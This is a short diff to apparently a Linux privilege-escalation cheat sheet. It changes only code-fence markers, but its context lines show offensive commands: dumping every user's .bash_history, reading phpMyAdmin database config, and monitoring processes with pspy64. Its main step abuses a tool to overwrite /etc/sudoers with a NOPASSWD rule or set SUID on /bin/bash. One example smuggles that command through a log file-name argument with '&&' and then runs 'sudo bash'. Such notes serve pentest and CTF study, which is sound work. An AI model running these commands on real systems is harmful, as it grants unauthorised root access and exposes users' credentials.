@@ -231,7 +231,7 @@ find /home -name .bash_history -exec cat {} \;
 ### check config files
 /etc/phpmyadmin/config-db.php
 
-``` 
+
 ### pspy64
 try `timeout 180 ./pspy64 -i 1000` (--> will monitor 180seconds)
 
@@ -241,7 +241,7 @@ try `timeout 180 ./pspy64 -i 1000` (--> will monitor 180seconds)
 
 ### Some special cases
 Abuse some tools to implement `'<username> ALL=(ALL) NOPASSWD: ALL'> /etc/sudoers ` or `chmod u+s /bin/bash`
-```
+
 - Case1:   
 /usr/local/bin/log_reader "1.log&&echo 'observer ALL=(root) NOPASSWD: ALL' > /etc/sudoers"
 sudo bash
